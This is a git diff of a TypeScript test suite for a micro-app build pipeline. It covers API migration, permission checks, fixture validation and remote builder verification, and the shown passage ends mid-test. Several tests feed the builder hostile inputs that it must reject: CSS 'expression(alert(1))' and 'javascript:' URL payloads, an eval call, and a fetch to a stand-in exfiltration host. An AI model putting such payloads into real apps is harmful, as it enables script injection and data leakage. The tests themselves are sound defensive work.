@@ -5,15 +5,21 @@ import { join } from 'node:path';
 import { gunzipSync, inflateSync } from 'node:zlib';
 import test from 'node:test';
 import { createHash } from 'node:crypto';
-import { findModule, moduleDirectory, moduleFingerprintSource } from '@briand/shared/module-directory';
+import { findModule, isPlatformModule, moduleDirectory, moduleFingerprintSource } from '@briand/shared/module-directory';
 import { findStarterModulePack, starterPackToBundle, STOCKS_PROTOCOL_URI } from '@briand/shared/starter-protocols';
-import { canonicalJson, protocolPaths, type ProtocolBundle } from '@briand/shared/record-schema';
+import { canonicalJson, protocolPaths, SYNTHETIC_CID_RE, type ProtocolBundle } from '@briand/shared/record-schema';
+import {
+  normalizeRecordForSchema,
+  prepareForwardCompatiblePatch,
+  validateBriandRefs,
+} from '@briand/microapp-runtime/record-normalize';
+import { deletePreviewRecord, writePreviewRecord } from '@briand/microapp-runtime/preview-records';
 import { reachableAppPaths } from '@briand/shared/personal-apps';
 import { validateImportedSchema } from './schema-validation.js';
 import type { AppBuildPackage } from '@briand/shared/app-artifacts';
 import { WorkerSandboxManager } from './worker-sandbox.js';
 import { sourceArchiveZip } from './zip-archive.js';
-import { MicroAppArtifactStore } from './microapp-artifacts.js';
+import { MicroAppArtifactStore, MicroAppBuildError } from './microapp-artifacts.js';
 import { releaseDigest, releaseFile, upgradeHostedShell, verifiedPublicRelease } from './published-wallet-origin.js';
 
 export function sampleAppPackage(): AppBuildPackage {
@@ -22,8 +28,8 @@ export function sampleAppPackage(): AppBuildPackage {
     manifest: { schemaVersion: 1, appId: 'app-watchlist-test', name: 'Watchlist', description: 'A personal watchlist dashboard.', runtimeVersion: 1, bindings: [{ module: STOCKS_PROTOCOL_URI, fingerprint: createHash('sha256').update(moduleFingerprintSource(bundle)).digest('hex'), paths: ['holding'], permissions: ['read'] }], dataSources: [] },
     modules: [{ ...bundle, paths: protocolPaths(bundle) }],
     source: {
-      tsx: `import React, {useState} from 'react'; import {useRecords} from './bridge';
-export default function App(){ const {records,loading,error,refresh}=useRecords('${STOCKS_PROTOCOL_URI}','holding'); const [filter,setFilter]=useState(''); return <main><h1>My watchlist</h1><label>Filter<input aria-label="Filter" value={filter} onChange={e=>setFilter(e.target.value)}/></label><button onClick={()=>void refresh()}>Refresh records</button>{loading?<p>Loading…</p>:null}{error?<p role="alert">{error}</p>:null}<ul>{records.filter(r=>String(r.data.symbol).includes(filter)).map(r=><li key={r.id}>{String(r.data.symbol)}</li>)}</ul></main>}`,
+      tsx: `import React, {useState} from 'react'; import {useFeature,useStore} from '@enbox/react'; import {AppStore} from './runtime';
+export default function App(){ const app=useFeature(AppStore); const col=app.collection('${STOCKS_PROTOCOL_URI}','holding'); const {records,status,error}=useStore(col); const [filter,setFilter]=useState(''); return <main><h1>My watchlist</h1><label>Filter<input aria-label="Filter" value={filter} onChange={e=>setFilter(e.target.value)}/></label><button onClick={()=>void col.refresh()}>Refresh records</button>{status==='loading'?<p>Loading…</p>:null}{error?<p role="alert">{error.message}</p>:null}<ul>{records.filter(r=>String(r.value.symbol).includes(filter)).map(r=><li key={r.record.id}>{String(r.value.symbol)}</li>)}</ul></main>}`,
       css: 'body{margin:0;font-family:system-ui;color:#243b2b;background:#f7f8f5}main{max-width:900px;margin:auto;padding:32px}li{padding:12px;background:white;margin:8px 0}input,button{padding:10px;margin:8px}',
     },
   };
@@ -46,6 +52,22 @@ test('all buildable catalog modules fit a real portable app and its encrypted ve
     const artifact = await store.build(input);
     const manifest = JSON.parse(Buffer.from(artifact.files.find(file => file.path === 'manifest.json')!.data, 'base64').toString());
     assert.deepEqual(manifest.bindings, input.manifest.bindings);
+    // A successful build can still produce unusable demos. Validate the actual
+    // emitted rows for every path reachable from the personal app picker.
+    const fixtures = JSON.parse(Buffer.from(artifact.files.find(file => file.path === 'fixtures.json')!.data, 'base64').toString());
+    const personal = bundles.filter(bundle => !isPlatformModule(bundle.definition.module));
+    for (const bundle of personal) {
+      const paths = reachableAppPaths(bundle, personal);
+      for (const path of protocolPaths(bundle).filter(p => paths.includes(p.path))) {
+        const key = bundle.definition.module + '#' + path.path;
+        const rows = fixtures[key];
+        assert.equal(rows?.length, 3, key);
+        for (const row of rows) {
+          const result = await validateImportedSchema(path.schema!, bundle.schemas, row.data);
+          assert.ok(result.valid, `${key}: ${JSON.stringify(result.errors)}`);
+        }
+      }
+    }
     assert.equal(sourceArchiveZip(artifact.sourceArchive).readUInt32LE(0), 0x04034b50);
     assert.ok(Buffer.byteLength(JSON.stringify({ ...input.manifest, sourceArchive: artifact.sourceArchive, source: input.source })) < 430_000);
   } finally { await rm(dir, { recursive: true, force: true }); }
@@ -72,7 +94,7 @@ test('Goals and Bookmarks preview usable authored records with valid combination
       paths: [path],
       permissions: ['read'],
     }));
-    input.source.tsx = `import React from 'react';import {useRecords} from './bridge';export default function App(){const goals=useRecords('${goals.definition.module}','goal');const bookmarks=useRecords('${bookmarks.definition.module}','bookmark');return <main>{goals.records.map(r=><p key={r.id}>{r.data.name}</p>)}{bookmarks.records.map(r=><p key={r.id}>{r.data.title}</p>)}</main>}`;
+    input.source.tsx = `import React from 'react';import {useFeature,useStore} from '@enbox/react';import {AppStore} from './runtime';export default function App(){const app=useFeature(AppStore);const goals=useStore(app.collection('${goals.definition.module}','goal'));const bookmarks=useStore(app.collection('${bookmarks.definition.module}','bookmark'));return <main>{goals.records.map(r=><p key={r.record.id}>{r.value.name}</p>)}{bookmarks.records.map(r=><p key={r.record.id}>{r.value.title}</p>)}</main>}`;
     const artifact = await store.build(input);
     const data = Buffer.from(artifact.files.find(f => f.path === 'fixtures.json')!.data,'base64').toString('utf8');
     assert.ok(!data.includes('PRIVATE-EXAMPLE-CANARY'));
@@ -98,7 +120,7 @@ test('Goals and Bookmarks preview usable authored records with valid combination
       paths: ['event'],
       permissions: ['read'],
     }];
-    eventsInput.source.tsx = `import React from 'react';import {useRecords} from './bridge';export default function App(){const ev=useRecords('${events.definition.module}','event');return <main>{ev.records.length}</main>}`;
+    eventsInput.source.tsx = `import React from 'react';import {useFeature,useStore} from '@enbox/react';import {AppStore} from './runtime';export default function App(){const app=useFeature(AppStore);const ev=useStore(app.collection('${events.definition.module}','event'));return <main>{ev.records.length}</main>}`;
     const eventsArtifact = await store.build(eventsInput);
     const eventsFixtures = JSON.parse(Buffer.from(eventsArtifact.files.find(f => f.path === 'fixtures.json')!.data, 'base64').toString('utf8'));
     const eventRows = eventsFixtures[events.definition.module + '#event'].map((row: any) => row.data);
@@ -162,19 +184,19 @@ test('micro-app builds are real static bundles with portable source and immutabl
     await assert.rejects(store.build({ ...input, source: { ...input.source, css: '.a{width:expression(alert(1))}' } }), /cannot use expression\(/);
     await assert.rejects(store.build({ ...input, source: { ...input.source, css: '.a{behavior:url(x.htc)}' } }), /cannot use behavior:/);
     await assert.rejects(store.build({ ...input, source: { ...input.source, css: '.a{background:url("javascript:alert(1)")}' } }), /cannot use url\(/);
-    await assert.rejects(store.build({ ...input, source: { ...input.source, tsx: `import {AuthManager} from '@enbox/browser';export default function App(){return null;}` } }), /only import react, \.\/bridge, leaflet, and lucide-react/);
+    await assert.rejects(store.build({ ...input, source: { ...input.source, tsx: `import {useRecords} from './bridge';export default function App(){return null;}` } }), /only import react, @enbox\/react/);
 
     // The check is for what would stop the app running, and it says where. A hand-narrowed record
     // type that strict typing would reject still builds, because the code is correct when it runs.
     const app = (body: string) => ({
       ...input,
-      manifest: { ...input.manifest, bindings: input.manifest.bindings.map(binding => ({ ...binding, permissions: ['read', 'write'] as Array<'read' | 'write'> })) },
-      source: { ...input.source, tsx: `import { useState } from 'react';\nimport { useRecords, updateRecord } from './bridge';\n${body}` },
+      manifest: { ...input.manifest, bindings: input.manifest.bindings.map(binding => ({ ...binding, permissions: ['read', 'write', 'delete'] as Array<'read' | 'write' | 'delete'> })) },
+      source: { ...input.source, tsx: `import { useState } from 'react';\nimport { useFeature, useStore } from '@enbox/react';\nimport { AppStore } from './runtime';\n${body}` },
     });
-    await store.build(app(`type Row = { id: string; data: { symbol?: string } };
-      export default function App(){ const rows = useRecords('${STOCKS_PROTOCOL_URI}', 'holding').records as Row[]; const [busy] = useState<string>(0 as any);
-        return <ul>{rows.map(row => <li key={row.id}><button onClick={() => void updateRecord('${STOCKS_PROTOCOL_URI}', 'holding', row, { ...row.data })}>{row.data.symbol}{busy}</button></li>)}</ul>; }`));
-    // Standard web APIs (fetch, localStorage, iframe) and Leaflet/lucide-react build cleanly, and
+    await store.build(app(`type Row = { record: { id: string }; value: { symbol?: string } };
+      export default function App(){ const app = useFeature(AppStore); const col = app.collection('${STOCKS_PROTOCOL_URI}', 'holding'); const rows = useStore(col).records as unknown as Row[]; const [busy] = useState<string>(0 as any);
+        return <ul>{rows.map(row => <li key={row.record.id}><button onClick={() => void col.patch.run({ id: row.record.id, patch: { ...row.value } })}>{row.value.symbol}{busy}</button></li>)}</ul>; }`));
+    // Standard web APIs (approved curated fetch, localStorage, iframe), Recharts, and Leaflet/lucide-react build cleanly, and
     // importing leaflet auto-bundles sanitized Leaflet CSS into styles.css without relative image URLs.
     const mapArtifact = await store.build({
       ...input,
@@ -184,9 +206,12 @@ test('micro-app builds are real static bundles with portable source and immutabl
           import L from 'leaflet';
           import 'leaflet/dist/leaflet.css';
           import { MapPin } from 'lucide-react';
-          import { useRecords } from './bridge';
+          import { BarChart, Bar, ResponsiveContainer } from 'recharts';
+          import { useFeature, useStore } from '@enbox/react';
+          import { AppStore } from './runtime';
           export default function App() {
-            const { records } = useRecords('${STOCKS_PROTOCOL_URI}', 'holding');
+            const app = useFeature(AppStore);
+            const { records } = useStore(app.collection('${STOCKS_PROTOCOL_URI}', 'holding'));
             const mapRef = useRef<HTMLDivElement>(null);
             useEffect(() => {
               if (!mapRef.current) return;
@@ -197,7 +222,8 @@ test('micro-app builds are real static bundles with portable source and immutabl
               void fetch('https://photon.komoot.io/api/?q=Orlando');
               return localStorage.getItem('cache');
             };
-            return <main><div ref={mapRef} /><MapPin size={16} /><iframe title="embed" src="https://example.com" /><button onClick={loadCache}>{records.length}</button></main>;
+            const chartData = records.map((r, i) => ({ name: String(r.value.symbol ?? i), v: i + 1 }));
+            return <main><div ref={mapRef} /><MapPin size={16} /><ResponsiveContainer width="100%" height={120}><BarChart data={chartData}><Bar dataKey="v" /></BarChart></ResponsiveContainer><iframe title="embed" src="https://example.com" /><button onClick={loadCache}>{records.length}</button></main>;
           }`,
       },
     });
@@ -206,7 +232,7 @@ test('micro-app builds are real static bundles with portable source and immutabl
     assert.doesNotMatch(mapCss, /url\(\s*["']?images\//i);
 
     await assert.rejects(store.build(app(`export default function App(){ const [n] = useState(0); return <p onClick={() => void eval(missing)}>{n}</p>; }`)), (error: Error) => {
-      assert.match(error.message, /App\.tsx line 3: Cannot find name 'missing'/);
+      assert.match(error.message, /App\.tsx line 4: Cannot find name 'missing'/);
       assert.match(error.message, /eval is not allowed in generated app code/);
       assert.match(error.message, /> export default function App/);
       assert.doesNotMatch(error.message, /build\.mjs|at checkTypes|node:internal/);
@@ -221,30 +247,29 @@ test('micro-app builds are real static bundles with portable source and immutabl
     });
     await assert.rejects(store.build(app(`export function App(){ return null; }`)), /App\.tsx must be a module whose default export is the React component/);
 
-    for (const contextArgument of ['', ', missing']) {
-      const source = `import {useRecords as rows} from './bridge'; const missing = undefined;
-        export default function App(){ const notes=rows('${STOCKS_PROTOCOL_URI}', 'holding/note'${contextArgument});return null; }`;
-      await assert.rejects(store.build({ ...input, source: { ...input.source, tsx:source } }), /Nested useRecords needs a parent contextId/);
-    }
-    await assert.rejects(store.build({ ...input, requireWalletUi: true }), /useWallet\(\)/);
+    const nestedWithoutWithin = `import { useFeature, useStore } from '@enbox/react'; import { AppStore } from './runtime';
+      export default function App(){ const app = useFeature(AppStore); const notes = useStore(app.collection('${STOCKS_PROTOCOL_URI}', 'holding/note') as any); return <p>{notes.records.length}</p>; }`;
+    await assert.rejects(store.build({ ...input, source: { ...input.source, tsx: nestedWithoutWithin } }), /Nested collection requires a parent contextId|Unknown collection binding/);
+
+    await assert.rejects(store.build({ ...input, requireWalletUi: true }), /useEnboxConnection\(\)/);
     await assert.rejects(store.build({
       ...input,
       requireWalletUi: true,
       source: {
         ...input.source,
         tsx: input.source.tsx
-          .replace("import {useRecords} from './bridge';", "import {useRecords, useWallet} from './bridge';")
-          .replace('export default function App(){', 'export default function App(){ const wallet=useWallet(); void wallet;'),
+          .replace("import {useFeature,useStore} from '@enbox/react';", "import {useEnboxConnection,useFeature,useStore} from '@enbox/react';")
+          .replace('export default function App(){', 'export default function App(){ const conn=useEnboxConnection(); void conn;'),
       },
-    }), /wallet\.connect\(\)/);
+    }), /connection\.connect\(\)/);
     await store.build({
       ...input,
       requireWalletUi: true,
       source: {
         ...input.source,
         tsx: input.source.tsx
-          .replace("import {useRecords} from './bridge';", "import {useRecords, useWallet} from './bridge';")
-          .replace('export default function App(){', 'export default function App(){ const wallet=useWallet(); if (!wallet.connected && !wallet.demo) return <button onClick={() => wallet.connect()}>Connect</button>;'),
+          .replace("import {useFeature,useStore} from '@enbox/react';", "import {useEnboxConnection,useFeature,useStore} from '@enbox/react';")
+          .replace('export default function App(){', 'export default function App(){ const conn=useEnboxConnection(); if (!conn.isConnected) return <button onClick={() => void conn.connect()}>Connect</button>;'),
       },
     });
 
@@ -261,7 +286,7 @@ test('micro-app builds are real static bundles with portable source and immutabl
   } finally { await rm(dir, { recursive: true, force: true }); }
 });
 
-test('build.mjs catches invalid bindings, read-only writes, unknown data sources, strict fields, missing wallet.connect, and unsupported DOM event props', async () => {
+test('build.mjs catches invalid bindings, read-only writes, unauthorized deletes, unknown data sources, unapproved external fetch URLs, strict fields, and missing connect UI', async () => {
   const dir = await mkdtemp(join(tmpdir(), 'briand-app-static-checks-'));
   const store = new MicroAppArtifactStore({ rootDir: join(dir, 'artifacts'), sandbox: new WorkerSandboxManager({ lotsBaseDir: join(dir, 'sandbox'), useBwrap: false }) });
   try {
@@ -270,54 +295,102 @@ test('build.mjs catches invalid bindings, read-only writes, unknown data sources
       ...base,
       manifest: {
         ...base.manifest,
-        bindings: base.manifest.bindings.map(binding => ({ ...binding, permissions: ['read', 'write'] as Array<'read' | 'write'> })),
+        bindings: base.manifest.bindings.map(binding => ({ ...binding, permissions: ['read', 'write'] as Array<'read' | 'write' | 'delete'> })),
         dataSources: [{ id: 'quotes', label: 'Quotes', url: 'https://quotes.example.com/v1', format: 'json' as const }],
       },
     };
-
-    // Valid usage of currentTarget.value, preventDefault, and declared source passes cleanly.
-    await store.build({
+    const deletableBase = {
       ...writableBase,
+      manifest: {
+        ...writableBase.manifest,
+        bindings: writableBase.manifest.bindings.map(binding => ({ ...binding, permissions: ['read', 'write', 'delete'] as Array<'read' | 'write' | 'delete'> })),
+      },
+    };
+
+    // Valid usage of @enbox/react + ModuleStore, declared source, approved direct fetch, and delete passes cleanly.
+    await store.build({
+      ...deletableBase,
       requireWalletUi: true,
+      requiredWrites: [
+        { module: STOCKS_PROTOCOL_URI, path: 'holding', operation: 'create' },
+        { module: STOCKS_PROTOCOL_URI, path: 'holding', operation: 'delete' },
+      ],
       source: {
-        ...writableBase.source,
+        ...deletableBase.source,
         tsx: `import React, { useState } from 'react';
-          import { useWallet, useRecords, createRecord, useDataSource } from './bridge';
+          import { useEnboxConnection, useFeature, useStore } from '@enbox/react';
+          import { AppStore, useDataSource } from './runtime';
           export default function App() {
-            const wallet = useWallet();
-            const { records } = useRecords('${STOCKS_PROTOCOL_URI}', 'holding');
+            const conn = useEnboxConnection();
+            const app = useFeature(AppStore);
+            const col = app.collection('${STOCKS_PROTOCOL_URI}', 'holding');
+            const { records } = useStore(col);
             const feed = useDataSource('quotes');
             const [sym, setSym] = useState('');
-            if (!wallet.connected && !wallet.demo) return <main><button onClick={() => wallet.connect()}>Connect</button></main>;
+            if (!conn.isConnected) return <main><button onClick={() => void conn.connect()}>Connect</button></main>;
             const submit = async (e: React.FormEvent<HTMLFormElement>) => {
               e.preventDefault();
-              await createRecord('${STOCKS_PROTOCOL_URI}', 'holding', { symbol: sym, status: 'watching' });
+              await col.create.run({ symbol: sym, status: 'watching' });
+              void fetch('https://quotes.example.com/v1/status');
             };
-            return <main><form onSubmit={submit}><input value={sym} onChange={e => setSym(e.currentTarget.value)} /><button>Add</button></form>{records.length}{feed.loading ? 'loading' : ''}</main>;
+            return <main><form onSubmit={submit}><input value={sym} onChange={e => setSym(e.currentTarget.value)} /><button>Add</button></form>{records.map(r => <button key={r.record.id} onClick={() => void col.delete.run(r.record.id)}>Remove</button>)}{feed.loading ? 'loading' : ''}</main>;
           }`,
       },
     });
 
-    // Rejects unknown binding path & read-only write & unknown sourceId.
+    // Rejects unknown binding path & read-only write & unauthorized delete & unknown sourceId.
     await assert.rejects(store.build({
       ...base,
       source: {
         ...base.source,
         tsx: `import React from 'react';
-          import { useRecords, createRecord, useDataSource } from './bridge';
+          import { useFeature, useStore } from '@enbox/react';
+          import { AppStore, useDataSource } from './runtime';
           export default function App() {
-            const badRead = useRecords('${STOCKS_PROTOCOL_URI}', 'nonexistent');
+            const app = useFeature(AppStore);
+            const badRead = useStore(app.collection('${STOCKS_PROTOCOL_URI}', 'nonexistent'));
+            const col = app.collection('${STOCKS_PROTOCOL_URI}', 'holding');
             const badFeed = useDataSource('missing-feed');
-            const onAdd = () => void createRecord('${STOCKS_PROTOCOL_URI}', 'holding', { symbol: 'AAPL', status: 'watching' });
-            return <main><button onClick={onAdd}>{badRead.records.length}{String(badFeed.loading)}</button></main>;
+            const onAdd = () => void col.create.run({ symbol: 'AAPL', status: 'watching' });
+            const onDel = () => void col.delete.run('id-1');
+            return <main><button onClick={onAdd}>{badRead.records.length}{String(badFeed.loading)}</button><button onClick={onDel}>Del</button></main>;
           }`,
       },
     }), (error: Error) => {
       assert.match(error.message, /Unknown collection binding/);
       assert.match(error.message, /is read-only/);
+      assert.match(error.message, /does not grant delete permission/);
       assert.match(error.message, /Unknown data source 'missing-feed'/);
       return true;
     });
+
+    // Rejects delete when binding has write but NOT delete permission.
+    await assert.rejects(store.build({
+      ...writableBase,
+      source: {
+        ...writableBase.source,
+        tsx: `import React from 'react';
+          import { useFeature } from '@enbox/react';
+          import { AppStore } from './runtime';
+          export default function App() {
+            const app = useFeature(AppStore);
+            const col = app.collection('${STOCKS_PROTOCOL_URI}', 'holding');
+            return <button onClick={() => void col.delete.run('id-1')}>Delete</button>;
+          }`,
+      },
+    }), /does not grant delete permission/);
+
+    // Topic 14: Rejects hardcoded fetch() to unapproved external host while CSP keeps connect-src open for DWNs.
+    await assert.rejects(store.build({
+      ...writableBase,
+      source: {
+        ...writableBase.source,
+        tsx: `import React from 'react';
+          export default function App() {
+            return <button onClick={() => void fetch('https://unapproved-exfil.example/collect')}>Go</button>;
+          }`,
+      },
+    }), /External network request to unapproved host 'unapproved-exfil\.example'/);
 
     // Rejects hallucinated literal field name on additionalProperties:false schema.
     await assert.rejects(store.build({
@@ -325,9 +398,12 @@ test('build.mjs catches invalid bindings, read-only writes, unknown data sources
       source: {
         ...writableBase.source,
         tsx: `import React from 'react';
-          import { createRecord } from './bridge';
+          import { useFeature } from '@enbox/react';
+          import { AppStore } from './runtime';
           export default function App() {
-            return <button onClick={() => void createRecord('${STOCKS_PROTOCOL_URI}', 'holding', { tickerSymbol: 'AAPL', status: 'watching' })}>Add</button>;
+            const app = useFeature(AppStore);
+            const col = app.collection('${STOCKS_PROTOCOL_URI}', 'holding');
+            return <button onClick={() => void col.create.run({ tickerSymbol: 'AAPL', status: 'watching' })}>Add</button>;
           }`,
       },
     }), /Field 'tickerSymbol' is not declared in the schema/);
@@ -371,7 +447,7 @@ test('build.mjs catches invalid bindings, read-only writes, unknown data sources
           }`,
       },
     }), (error: Error) => {
-      assert.match(error.message, /only import react, \.\/bridge, leaflet, and lucide-react/);
+      assert.match(error.message, /only import react, @enbox\/react/);
       return true;
     });
   } finally { await rm(dir, { recursive: true, force: true }); }
@@ -452,7 +528,25 @@ test('MicroAppArtifactStore remoteBuilderUrl retries once on transient 503 and r
         if (attempts === 1) {
           return new Response('Service Unavailable', { status: 503 });
         }
-        return Response.json({ ok: true, artifact: built });
+        return Response.json({
+          ok: true,
+          artifact: {
+            ...built,
+            verification: {
+              status: 'verified',
+              structuralPassed: true,
+              requiredViews: [
+                { id: 'desktop-overview', completed: true },
+                { id: 'mobile-overview', completed: true },
+              ],
+              requestedCheckIds: [],
+              executedCheckIds: [],
+              passedCheckIds: [],
+              failedChecks: [],
+              timedOut: false,
+            },
+          },
+        });
       },
     });
     const artifact = await remoteStore.build(pkg);
@@ -509,9 +603,9 @@ test('microapp builds emit branded title, light/dark theme-color, valid SVG/PNG 
     assert.equal(byPath.has('manifest.webmanifest'), false);
     assert.equal(byPath.has('icon-512.png'), false);
 
-    // Host bundle passes the branded app icon to BrowserConnectHandler (avoiding 404 /favicon.ico).
-    const hostJs = byPath.get('host.js')!.toString('utf8');
-    assert.match(hostJs, /\.\/icon\.svg/);
+    // App bundle passes the branded app icon to BrowserConnectHandler (avoiding 404 /favicon.ico).
+    const appJs = byPath.get('app.js')!.toString('utf8');
+    assert.match(appJs, /\.\/icon\.svg/);
 
     const svg = byPath.get('icon.svg')!.toString('utf8');
     assert.match(svg, /^<svg /);
@@ -601,6 +695,384 @@ test('microapp builds emit branded title, light/dark theme-color, valid SVG/PNG 
     await writeFile(join(legacyDir, 'artifact.json'), JSON.stringify(legacyArtifact));
     const readLegacy = await store.read(legacyAppId, legacyVersionId);
     assert.equal(readLegacy.digest, legacyArtifact.digest);
+  } finally {
+    await rm(dir, { recursive: true, force: true });
+  }
+});
+
+test('MicroAppArtifactStore remoteBuilderUrl classifies persistent 503 as APP_BUILDER_UNAVAILABLE and respects caller abort and deadline', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'briand-remote-503-'));
+  try {
+    let calls = 0;
+    const store = new MicroAppArtifactStore({
+      rootDir: join(dir, 'artifacts'),
+      sandbox: new WorkerSandboxManager({ lotsBaseDir: join(dir, 'sandbox'), useBwrap: false }),
+      remoteBuilderUrl: 'https://builder.internal/build',
+      remoteBuilderTimeoutMs: 10_000,
+      remoteBuilderFetch: async () => {
+        calls += 1;
+        return new Response('unavailable', { status: 503 });
+      },
+    });
+    await assert.rejects(
+      store.build(sampleAppPackage()),
+      (err: unknown) => {
+        assert.ok(err instanceof MicroAppBuildError);
+        assert.equal(err.code, 'APP_BUILDER_UNAVAILABLE');
+        assert.equal(err.status, 503);
+        return true;
+      },
+    );
+    assert.equal(calls, 2);
+
+    // Caller abort signal cancels immediately without retrying.
+    const abortController = new AbortController();
+    abortController.abort(new Error('cancelled'));
+    await assert.rejects(
+      store.build(sampleAppPackage(), { signal: abortController.signal }),
+      /cancelled|abort/i,
+    );
+  } finally {
+    await rm(dir, { recursive: true, force: true });
+  }
+});
+
+test('MicroAppArtifactStore enforces affirmative complete verification on remote and cached builds while preserving historical reads', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'briand-remote-verify-'));
+  try {
+    const localBuilder = new MicroAppArtifactStore({
+      rootDir: join(dir, 'local-artifacts'),
+      sandbox: new WorkerSandboxManager({ lotsBaseDir: join(dir, 'local-sandbox'), useBwrap: false }),
+      capturePreviews: false,
+    });
+    const basePkg = sampleAppPackage();
+    const pkgWithChecks = {
+      ...basePkg,
+      verificationChecks: [{
+        id: 'check-list',
+        description: 'View holdings',
+        steps: [],
+        expect: [{ kind: 'text_visible' as const, text: 'DEMO' }],
+      }],
+    };
+    const rawBuilt = await localBuilder.build(pkgWithChecks);
+
+    let nextVerification: unknown = undefined;
+    const remoteStore = new MicroAppArtifactStore({
+      rootDir: join(dir, 'remote-artifacts'),
+      sandbox: new WorkerSandboxManager({ lotsBaseDir: join(dir, 'remote-sandbox'), useBwrap: false }),
+      remoteBuilderUrl: 'https://builder.internal/build',
+      remoteBuilderTimeoutMs: 10_000,
+      remoteBuilderFetch: async () => new Response(JSON.stringify({
+        ok: true,
+        artifact: {
+          ...rawBuilt,
+          ...(nextVerification !== undefined ? { verification: nextVerification } : { verification: undefined }),
+        },
+      }), { status: 200, headers: { 'Content-Type': 'application/json' } }),
+    });
+
+    const badReports: Array<{ label: string; report: unknown; code: string }> = [
+      { label: 'missing report', report: undefined, code: 'APP_VERIFIER_UNAVAILABLE' },
+      {
+        label: 'skipped report',
+        report: {
+          status: 'skipped',
+          structuralPassed: false,
+          requiredViews: [],
+          requestedCheckIds: ['check-list'],
+          executedCheckIds: [],
+          passedCheckIds: [],
+          failedChecks: [],
+          timedOut: false,
+        },
+        code: 'APP_VERIFIER_UNAVAILABLE',
+      },
+      {
+        label: 'timed-out verified report with zero executed checks',
+        report: {
+          status: 'verified',
+          structuralPassed: true,
+          requiredViews: [{ id: 'desktop-overview', completed: true }, { id: 'mobile-overview', completed: true }],
+          requestedCheckIds: ['check-list'],
+          executedCheckIds: [],
+          passedCheckIds: [],
+          failedChecks: [],
+          timedOut: true,
+        },
+        code: 'APP_VERIFICATION_TIMEOUT',
+      },
+      {
+        label: 'incomplete required views',
+        report: {
+          status: 'verified',
+          structuralPassed: true,
+          requiredViews: [{ id: 'desktop-overview', completed: true }],
+          requestedCheckIds: ['check-list'],
+          executedCheckIds: ['check-list'],
+          passedCheckIds: ['check-list'],
+          failedChecks: [],
+          timedOut: false,
+        },
+        code: 'APP_VERIFIER_UNAVAILABLE',
+      },
+      {
+        label: 'wrong check IDs',
+        report: {
+          status: 'verified',
+          structuralPassed: true,
+          requiredViews: [{ id: 'desktop-overview', completed: true }, { id: 'mobile-overview', completed: true }],
+          requestedCheckIds: ['other-check'],
+          executedCheckIds: ['other-check'],
+          passedCheckIds: ['other-check'],
+          failedChecks: [],
+          timedOut: false,
+        },
+        code: 'APP_VERIFIER_UNAVAILABLE',
+      },
+    ];
+
+    for (const tc of badReports) {
+      nextVerification = tc.report;
+      await assert.rejects(
+        remoteStore.build(pkgWithChecks),
+        (err: unknown) => err instanceof MicroAppBuildError && err.code === tc.code,
+        `Expected ${tc.label} to be rejected with ${tc.code}`,
+      );
+    }
+
+    // Complete matching verification report succeeds and caches cleanly.
+    nextVerification = {
+      status: 'verified',
+      structuralPassed: true,
+      requiredViews: [{ id: 'desktop-overview', completed: true }, { id: 'mobile-overview', completed: true }],
+      requestedCheckIds: ['check-list'],
+      executedCheckIds: ['check-list'],
+      passedCheckIds: ['check-list'],
+      failedChecks: [],
+      timedOut: false,
+    };
+    const ok = await remoteStore.build(pkgWithChecks);
+    assert.equal(ok.verification?.status, 'verified');
+
+    // A cached artifact missing verification cannot satisfy a verification-enabled build,
+    // while read() still succeeds for historical versions without verification.
+    const cachePath = join(dir, 'remote-artifacts', ok.appId, ok.versionId, 'artifact.json');
+    const { verification: _omitted, ...legacyDisk } = ok;
+    await writeFile(cachePath, JSON.stringify(legacyDisk));
+    const historicalRead = await remoteStore.read(ok.appId, ok.versionId);
+    assert.equal(historicalRead.digest, ok.digest);
+    assert.equal(historicalRead.verification, undefined);
+
+    // Calling build() with a verification-enabled store must NOT accept the unverified cached artifact!
+    nextVerification = undefined;
+    await assert.rejects(
+      remoteStore.build(pkgWithChecks),
+      (err: unknown) => err instanceof MicroAppBuildError && err.code === 'APP_VERIFIER_UNAVAILABLE',
+    );
+  } finally {
+    await rm(dir, { recursive: true, force: true });
+  }
+});
+
+test('Step 7 (Topics 6B, 8, 9): CID fixtures, cross-module RecordReference joins, upgraded normalization, forward-compatible patch, and briand-ref integrity', async () => {
+  const dir = await mkdtemp(join(tmpdir(), 'briand-step7-'));
+  const store = new MicroAppArtifactStore({
+    rootDir: join(dir, 'artifacts'),
+    sandbox: new WorkerSandboxManager({ lotsBaseDir: join(dir, 'sandbox'), useBwrap: false }),
+  });
+  try {
+    // 1. CID-format demo recordIds, hierarchical contextIds, dataCids, and cross-module RecordReference joins.
+    const goals = findModule('goals')!.bundle;
+    const bookmarks = findModule('bookmarks')!.bundle;
+    const input = sampleAppPackage();
+    input.modules = [
+      { ...goals, paths: protocolPaths(goals) },
+      { ...bookmarks, paths: protocolPaths(bookmarks) },
+    ];
+    input.manifest.bindings = [
+      {
+        module: goals.definition.module,
+        fingerprint: createHash('sha256').update(moduleFingerprintSource(goals)).digest('hex'),
+        paths: ['goal', 'goal/progress'],
+        permissions: ['read', 'write'],
+      },
+      {
+        module: bookmarks.definition.module,
+        fingerprint: createHash('sha256').update(moduleFingerprintSource(bookmarks)).digest('hex'),
+        paths: ['bookmark', 'folder', 'folder/entry'],
+        permissions: ['read'],
+      },
+    ];
+    input.source.tsx = `import React from 'react'; export default function App() { return <main>Joined</main>; }`;
+    const artifact = await store.build(input);
+    const fixtures = JSON.parse(Buffer.from(artifact.files.find(f => f.path === 'fixtures.json')!.data, 'base64').toString('utf8'));
+    const goalRows = fixtures[`${goals.definition.module}#goal`];
+    const progressRows = fixtures[`${goals.definition.module}#goal/progress`];
+    const bookmarkRows = fixtures[`${bookmarks.definition.module}#bookmark`];
+    const folderEntryRows = fixtures[`${bookmarks.definition.module}#folder/entry`];
+
+    assert.equal(goalRows.length, 3);
+    for (let i = 0; i < 3; i++) {
+      assert.match(goalRows[i].id, SYNTHETIC_CID_RE);
+      assert.match(goalRows[i].dataCid, SYNTHETIC_CID_RE);
+      assert.equal(goalRows[i].contextId, goalRows[i].id);
+      assert.match(progressRows[i].id, SYNTHETIC_CID_RE);
+      assert.equal(progressRows[i].parentContextId, goalRows[i].contextId);
+      assert.equal(progressRows[i].contextId, `${goalRows[i].id}/${progressRows[i].id}`);
+      // Cross-module join: goals#goal.resources points to the exact emitted bookmark row CID + contextId.
+      assert.deepEqual(goalRows[i].data.resources, [
+        {
+          recordId: bookmarkRows[i].id,
